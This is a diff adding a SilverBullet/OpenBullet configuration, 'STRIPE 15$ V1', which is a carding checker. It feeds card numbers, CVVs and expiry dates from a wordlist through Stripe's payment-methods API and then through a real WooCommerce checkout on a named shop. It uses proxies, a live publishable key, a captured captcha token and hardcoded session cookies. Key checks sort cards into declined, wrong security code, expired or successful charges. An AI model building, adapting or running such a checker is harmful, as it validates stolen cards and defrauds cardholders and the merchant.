@@ -1,0 +1,127 @@
+[SETTINGS]
+{
+  "Name": "STRIPE 15$ V1",
+  "SuggestedBots": 5,
+  "MaxCPM": 0,
+  "LastModified": "2024-10-10T18:22:45.3312084+00:00",
+  "AdditionalInfo": "",
+  "RequiredPlugins": [],
+  "Author": "@DX_EXPERT",
+  "Version": "1.1.4 [SB]",
+  "SaveEmptyCaptures": false,
+  "ContinueOnCustom": false,
+  "SaveHitsToTextFile": false,
+  "IgnoreResponseErrors": false,
+  "MaxRedirects": 8,
+  "NeedsProxies": true,
+  "OnlySocks": false,
+  "OnlySsl": false,
+  "MaxProxyUses": 0,
+  "BanProxyAfterGoodStatus": false,
+  "BanLoopEvasionOverride": -1,
+  "EncodeData": false,
+  "AllowedWordlist1": "cc",
+  "AllowedWordlist2": "cc",
+  "DataRules": [],
+  "CustomInputs": [],
+  "CaptchaUrl": "",
+  "IsBase64": false,
+  "FilterList": [],
+  "EvaluateMathOCR": false,
+  "SecurityProtocol": 0,
+  "ForceHeadless": false,
+  "AlwaysOpen": false,
+  "AlwaysQuit": false,
+  "QuitOnBanRetry": false,
+  "AcceptInsecureCertificates": true,
+  "DisableNotifications": false,
+  "DisableImageLoading": false,
+  "DefaultProfileDirectory": false,
+  "CustomUserAgent": "",
+  "RandomUA": false,
+  "CustomCMDArgs": "",
+  "Title": "STRIPE 15$ V1",
+  "IconPath": "Icon\\svbfile.ico",
+  "LicenseSource": null,
+  "Message": null,
+  "MessageColor": "#FFFFFFFF",
+  "HitInfoFormat": "[{hit.Type}][{hit.Proxy}] {hit.Data} - [{hit.CapturedString}]",
+  "AuthorColor": "#FFFFB266",
+  "WordlistColor": "#FFB5C2E1",
+  "BotsColor": "#FFA8FFFF",
+  "CustomInputColor": "#FFD6C7C7",
+  "CPMColor": "#FFFFFFFF",
+  "ProgressColor": "#FFAD93E3",
+  "HitsColor": "#FF66FF66",
+  "CustomColor": "#FFFFB266",
+  "ToCheckColor": "#FF7FFFD4",
+  "FailsColor": "#FFFF3333",
+  "RetriesColor": "#FFFFFF99",
+  "OcrRateColor": "#FF4698FD",
+  "ProxiesColor": "#FFFFFFFF"
+}
+
+[SCRIPT]
+#guid FUNCTION GenerateGUID -> VAR "guid" 
+
+#muid FUNCTION GenerateGUID -> VAR "muid" 
+
+#sid FUNCTION GenerateGUID -> VAR "sid" 
+
+REQUEST POST "https://api.stripe.com/v1/payment_methods" 
+  CONTENT "type=card&billing_details[name]=fdgsfg+fgfg&billing_details[address][line1]=gdfs&billing_details[address][line2]=fg&billing_details[address][state]=AK&billing_details[address][city]=fgfdg&billing_details[address][postal_code]=10010&billing_details[address][country]=US&billing_details[email]=lord57976%40gmail.com&billing_details[phone]=67845652467576&card[number]=<cc>&card[cvc]=<cvv>&card[exp_month]=<mes>&card[exp_year]=<ano>&guid=<guid>&muid=<muid>&sid=<sid>&payment_user_agent=stripe.js%2F23733a2a86%3B+stripe-js-v3%2F23733a2a86%3B+card-element&referrer=https%3A%2F%2Flemonadamedia.com&time_on_page=142421&key=pk_live_tjx9CaUXtH6gNN3ZPzGjQ11L00y176TjVA&radar_options[hcaptcha_token]=P1_eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJwYXNza2V5IjoiQ2VUbWc4ZklQTVZqOWYxQ2hhOTZhZWF2S3BPZjVpK2RMd2VlcTJuUzdVdGFHTWdQMXhyQ0VDdFl5Yk5jR21CWUVFdzNGQUlNODFLdVcvUVhIOWgyeHNPTzVVTVl0VGtMZTNJa0E1bXBDQ0VRQW83cVlXTW5CU29tdFl1TjJvNUlVbW1KUGM3MXVCQUhrV1lvSmFvLzF0VjB3NFh1bnMrSGtWd2QvelFNLzVwV2RhRWFSaExuVFBhVlB0MDBLcFFid1ZpRXZmSDFvZUhCdGNyMjZFTE92WlRFbEF2UFY3ek5wZzRHWkxXNFJFc2swWnFvcnF6ZjNBd2ppMFFpQThLeGlNaTNFbUVHYW5sTUwydDh2dms2VGRHY1YwZUFHWkVSQXAyZFlFbm5tNUVzUmZHL1o4K3FiaDdZMWVqa0JWMjJnb2hNRk0wNnByL3Z2UVkwZjBoT1RySWdMWFFiWDhaQmtjcTNMbG5jWWFwT0R5S0lXQndhOGdCZERXek42cFNUZDM3Tm9XY2VXcjJFQUEzQ2RUaDVaTWloNEU3ZFVMWnpXYlBuMWs4cDc4cXZud25LOWJ2alNXbTZueTJwNHkzemtQWFgvNjAyWkt3WFNRdUpnOGlYVHgrYXcrVFd4NmxDQnZJZmZYMWhMNFFZeStGT1U0OWxDTWZoWWJHZXJEU2hLcmE3NFhSMzNMNkJ5b1h0TWJqNTJZeXdjRzZEVWNaZTMya09CU0loeW8yaGFOeTIzV1NCN0JWSHM1V2ZHdndrRkRHSlRIRUt5TGpxRTRLbm4xM1Mvc3hVaXZrSXpzTm1lQ3JGZXdrOTYrRFNqbDVja3BpVVJpRy9ib2dkaHVmcThpYjdPOWMreGdWTTBVQnpaVGVReWY2Q2NSeVV1L0ZKU3RQUnZQZ1czck5oZkdFU2owYnhGaG1LZGx6ZC9GYW9YdWFNd3NmQXAyU2dTb1Z0WEFCaFozclVXTXNxc1htbjczekkvRHNEYzFRODJ5WXpESnV6R3VWNnR4NGJROGs2Wnd0b1NSTjdXL3dKeGxXZ3FsUkJNdm9UclhudnprSWtZdWNyOHg3N3ViMjZ5UytMVTVVZDhucXFhUGVGZXpLYVdkMHN3cjVua1lTZDB2dm90QmRId01ETFYxVnJKY3A1NUI4eWtmemFIaUx4OElGblFBYWFmdGMzVm9MZVFBdFdnejBPRmppWW00TXZab25GVGxycW1CdUxzaDZVdnhUcHYwY1FZNXRzTk5pUWUzbk94d3JnRmpMMFQ2WGw4RkI3bWpaZXFwU0tISWY1N1dPb0lNRGV0SE5WbWIzSVcyTXh2UnBnMnNIOTFiL2Q3Z3dqRXdVNUhFVFZJdjhwTVhSamlmZ2ROUEE1bldGWTZ2d1hlNUF2OXpNOU9zbC9hYnE2TG1pRzQrQXd2Z25mT3F6Sy9JVkNDNktPVjZ1c1A1VTVkaVphTzFIWW1LVjlRVmYyeW9Mb2cvRW5TU1lPMCtuL3hHUmllRU42OFNoNmxMM01QYkNsVzkvSFNrQkREM281UjVJTUhKTU9ReFp1dUhXZEJsL29NcjlCTjc0UjdhTTFKWVFpczdKTmxXTmN5b0ZnMFdZUDlZdmVxdEViWmQraTRGc3I1L1VyL2RqeWlHMUVKWVZmY3lOdThaaDdhOUE4b1NicWRFaVV0aUNMY3VYYkhRb0lkcU9aUlRLTDZNVVR2RVdTOCtNYm13azljS1VjZ3o2RWJPWXgvYmNjeWFRR2NEblFqck8rcXdYSzBDc3UxZFY2MXlVbmlnSDJid1B0NHVDMnJGYlpaTWRXbVhlVXp2d1dET2xGN0lSZjY0VjJwSzh6TFlSZ1BnRHpXT05nTXBnZ1didXBrV2tPZGdaWnNFWTFDR3RHYjhTQlBYMk1RTy9wU3RZcDdZWWVId2lWMHdUalVZU3pDa0dmdllTNEJwa0V1UjJuT1ZaT2ovbTFuOFZMc2NoMlFQS0JJbXEzWlIzazJ5VEhZUEFEazl5RitHclNLYkE2ZVkxZktURmhMOUdvbTVsNHhiR0JLK3ZGTFQ0NHBpZkIxT2sxUVFBbFBibzhmRW9yYTJOQzJ0RHB2MElBYTcxcjBVQmJSN3JpaXRoOXF2RnUyV1lPdlJSdVZxckZMcit1ZjJRc0xMQzlKNnd3aUlVUDhGd0l1ZlJzTllJNmZ0RzNpUTFaT2h5blpaWFp1bUlmd0ZrZkZwVCs2elhkemlMaXNrQzZhTFRWazhkemNmT0c1UUV3TDhYeStHQ1F5Wms3THVZQzhmU0tORzdRNDZ3SVpUZjYrb1FnNnNuZXpSV0tzanpiTGVHZnhObHFHYnNnYldiVFF2bW9WTytzcTVpa0FudnlhdUV0aERmblliL3Z1U3JlMERnbHJuZURpYkFzUjdORGkxTHJIejlUYW1sWVJiUGhjZFZFRVVuSUFEaVcwa0JLdUtQRFJhSFNhbjBhYTM1QUhvZWY4T0lZS2xIaVQyRmI0R0JjYkFSZHFENEZFMHFzbWxseGRGRm8vT0ZGWDlTVms2L041N1k0VWpGYXc5OCtHTHgyYzR1K1ZGWDdDQ000cllRNENGQnRVT2FjbVFGdVY3b1lpRDdiV0RiUE9OeHM3V1RMMXlOeWJnSGtxOTVOb1dMVFFuSWdURDBVMTBlQ1hiLzM0bWtrWGNrMGF3ZGc4SDFucUJMbzNRQ0xMZzhqcnpGNzZVYk1vbVRoMTVuS0t1MDg4Y296OUtXc05SNzNMT1JFUGRiRmtJNFNMcXVtSlpqMElmZEVEaHRINnh1eG56aElsZlVVMm9RTm1KMEorM1Vham50M3VhZEUydWJTaUhPcWtOTXphdDlnekxWZk1FWkpaaFVIbExNL1F1UUdoaUhwN0hEbzYrMHVMMWNFNmt0UnEwNytQWGt2VU9EbTVwSEkvNTJoTXV0ejRLMk5TZEU4dlFiUjV6SG9hS1JuVXd1MUxHb1lRakZjQTJqOUFOUUZFTW96M0tGWVBtaXNaalVtY240Y1RoVHR4NDVlSVIyTjRRbUEwUGl6VHVaTThwMmlPZz09IiwiZXhwIjoxNzI4NTgyMjI5LCJzaGFyZF9pZCI6NTM1NzY1NTksImtyIjoiNDcyOGNlZDQiLCJwZCI6MCwiY2RhdGEiOiJCb0tRZUFwMjAwUmNjQkFscmlMMEdQZ1hXYzhPOHJOeUtCNmtlb1E1Z1FSN0l3TDg4VlpFL1UxckNYWGZTQSsrc01OM213ZWdoMTBKUEQzNTRFVUhOdUlpMVpCa3UyRlhBdjBvTUkrYldYeXZ0bWxGejFLS3JKeWh4U3FwOHdTWmFjVDRWdkd3Uy9mNUlqb2NYeTIxbUtCTm9WUWNWTERUY2hobm5HeGlOTGtzTzg1VW8zdi9qK1VuV2V5VnBqdnFaMjNJTnlGQWVrWTg0dGNiIn0.crrpGXNhgfWoddGEh2PVwFUXtEQJDvRWVn-BZya26M8" 
+  CONTENTTYPE "application/x-www-form-urlencoded" 
+  HEADER "Host: api.stripe.com" 
+  HEADER "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:131.0) Gecko/20100101 Firefox/131.0" 
+  HEADER "Accept: application/json" 
+  HEADER "Accept-Language: en-GB,en;q=0.5" 
+  HEADER "Accept-Encoding: gzip, deflate, br, zstd" 
+  HEADER "Referer: https://js.stripe.com/" 
+  HEADER "Content-Type: application/x-www-form-urlencoded" 
+  HEADER "Content-Length: 4332" 
+  HEADER "Origin: https://js.stripe.com" 
+  HEADER "Connection: keep-alive" 
+  HEADER "Sec-Fetch-Dest: empty" 
+  HEADER "Sec-Fetch-Mode: cors" 
+  HEADER "Sec-Fetch-Site: same-site" 
+  HEADER "Priority: u=4" 
+  HEADER "TE: trailers" 
+
+KEYCHECK 
+  KEYCHAIN Failure OR 
+    KEY "<SOURCE>" DoesNotContain "\"id\"" 
+  KEYCHAIN Success OR 
+    KEY "\"id\"" 
+
+#id PARSE "<SOURCE>" JSON "id" -> VAR "id" 
+
+REQUEST POST "https://lemonadamedia.com/?wc-ajax=checkout" 
+  CONTENT "wc_order_attribution_source_type=organic&wc_order_attribution_referrer=https%3A%2F%2Fwww.google.com%2F&wc_order_attribution_utm_campaign=(none)&wc_order_attribution_utm_source=google&wc_order_attribution_utm_medium=organic&wc_order_attribution_utm_content=(none)&wc_order_attribution_utm_id=(none)&wc_order_attribution_utm_term=(none)&wc_order_attribution_utm_source_platform=(none)&wc_order_attribution_utm_creative_format=(none)&wc_order_attribution_utm_marketing_tactic=(none)&wc_order_attribution_session_entry=https%3A%2F%2Flemonadamedia.com%2F&wc_order_attribution_session_start_time=2024-10-10+17%3A38%3A47&wc_order_attribution_session_pages=8&wc_order_attribution_session_count=1&wc_order_attribution_user_agent=Mozilla%2F5.0+(Windows+NT+10.0%3B+Win64%3B+x64%3B+rv%3A131.0)+Gecko%2F20100101+Firefox%2F131.0&billing_first_name=fdgsfg&billing_last_name=fgfg&billing_company=fdgf&billing_country=US&billing_address_1=gdfs&billing_address_2=fg&billing_city=fgfdg&billing_state=AK&billing_postcode=10010&billing_phone=67845652467576&billing_email=lord57976%40gmail.com&shipping_first_name=&shipping_last_name=&shipping_company=&shipping_country=GB&shipping_address_1=&shipping_address_2=&shipping_city=&shipping_state=&shipping_postcode=&order_comments=&shipping_method%5B0%5D=printful_shipping_STANDARD&payment_method=stripe&woocommerce-process-checkout-nonce=2318837581&_wp_http_referer=%2F%3Fwc-ajax%3Dupdate_order_review&stripe_source=<id>" 
+  CONTENTTYPE "application/x-www-form-urlencoded" 
+  HEADER "Host: lemonadamedia.com" 
+  HEADER "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:131.0) Gecko/20100101 Firefox/131.0" 
+  HEADER "Accept: application/json, text/javascript, */*; q=0.01" 
+  HEADER "Accept-Language: en-GB,en;q=0.5" 
+  HEADER "Accept-Encoding: gzip, deflate, br, zstd" 
+  HEADER "Content-Type: application/x-www-form-urlencoded; charset=UTF-8" 
+  HEADER "X-Requested-With: XMLHttpRequest" 
+  HEADER "Content-Length: 1469" 
+  HEADER "Origin: https://lemonadamedia.com" 
+  HEADER "Connection: keep-alive" 
+  HEADER "Referer: https://lemonadamedia.com/checkout/" 
+  HEADER "Cookie: nitroCachedPage=0; sbjs_migrations=1418474375998%3D1; sbjs_current_add=fd%3D2024-10-10%2017%3A38%3A47%7C%7C%7Cep%3Dhttps%3A%2F%2Flemonadamedia.com%2F%7C%7C%7Crf%3Dhttps%3A%2F%2Fwww.google.com%2F; sbjs_first_add=fd%3D2024-10-10%2017%3A38%3A47%7C%7C%7Cep%3Dhttps%3A%2F%2Flemonadamedia.com%2F%7C%7C%7Crf%3Dhttps%3A%2F%2Fwww.google.com%2F; sbjs_current=typ%3Dorganic%7C%7C%7Csrc%3Dgoogle%7C%7C%7Cmdm%3Dorganic%7C%7C%7Ccmp%3D%28none%29%7C%7C%7Ccnt%3D%28none%29%7C%7C%7Ctrm%3D%28none%29%7C%7C%7Cid%3D%28none%29%7C%7C%7Cplt%3D%28none%29%7C%7C%7Cfmt%3D%28none%29%7C%7C%7Ctct%3D%28none%29; sbjs_first=typ%3Dorganic%7C%7C%7Csrc%3Dgoogle%7C%7C%7Cmdm%3Dorganic%7C%7C%7Ccmp%3D%28none%29%7C%7C%7Ccnt%3D%28none%29%7C%7C%7Ctrm%3D%28none%29%7C%7C%7Cid%3D%28none%29%7C%7C%7Cplt%3D%28none%29%7C%7C%7Cfmt%3D%28none%29%7C%7C%7Ctct%3D%28none%29; sbjs_udata=vst%3D1%7C%7C%7Cuip%3D%28none%29%7C%7C%7Cuag%3DMozilla%2F5.0%20%28Windows%20NT%2010.0%3B%20Win64%3B%20x64%3B%20rv%3A131.0%29%20Gecko%2F20100101%20Firefox%2F131.0; sbjs_session=pgs%3D8%7C%7C%7Ccpg%3Dhttps%3A%2F%2Flemonadamedia.com%2Fcheckout%2F; mmuid=6a6b264f4550120b; _ga=GA1.2.902499378.1728581928; _gid=GA1.2.834843319.1728581928; _li_dcdm_c=.lemonadamedia.com; _lc2_fpi=931a08133b8e--01j9vr61cqakzqe95vv2jg1gyf; _fbp=fb.1.1728581928500.474604270928285932; sa-r-source=www.google.com; sa-r-date=2024-10-10T17:38:48.597Z; sa-user-id=s%253A0-fbc51423-8782-5b7b-6ca2-8a266fd10906.FKvwZmeGMW819mehqzcbznMLStWbeozcuftEeABoabI; sa-user-id-v2=s%253A-8UUI4eCW3tsooomb9EJBiOy9TE.XFhqWbLnAEJMbIn2IIJgPS7xxvaBeus3Oov5z3VtFg0; sa-user-id-v3=s%253AAQAKIEouNTiHjPGIJb2WkD9NQH3YEqANaQ1haoV5tw3_--XVEPEBGAQgqKKguAYwAToEPHnhlkIED0azLg.1XkG9axPaU87W5bbHj9DilWSRPW4pc7OlH1kPKjwQ5s; store_noticea935bd97f1d61a53b1165ef667d00e69=hidden; __stripe_mid=<muid>; __stripe_sid=<sid>; woocommerce_items_in_cart=1; woocommerce_cart_hash=b0329726151255b0ea9b06c7315a9565; wp_woocommerce_session_0ca45ecce744d02e14b5eecb6468dfeb=t_62626612d26ce85355c4ff31575a4b%7C%7C1728754757%7C%7C1728751157%7C%7C09c4e130212f83ab32f21d860d629f0e" 
+  HEADER "Sec-Fetch-Dest: empty" 
+  HEADER "Sec-Fetch-Mode: cors" 
+  HEADER "Sec-Fetch-Site: same-origin" 
+
+KEYCHECK 
+  KEYCHAIN Success OR 
+    KEY "result\":\"success" 
+  KEYCHAIN Custom "CUSTOM" OR 
+    KEY "The card's security code is incorrect." 
+  KEYCHAIN Failure OR 
+    KEY "The card number is incorrect." 
+    KEY "The card was declined." 
+    KEY "The card has expired." 
+    KEY "Payment processing failed. Please retry." 
+
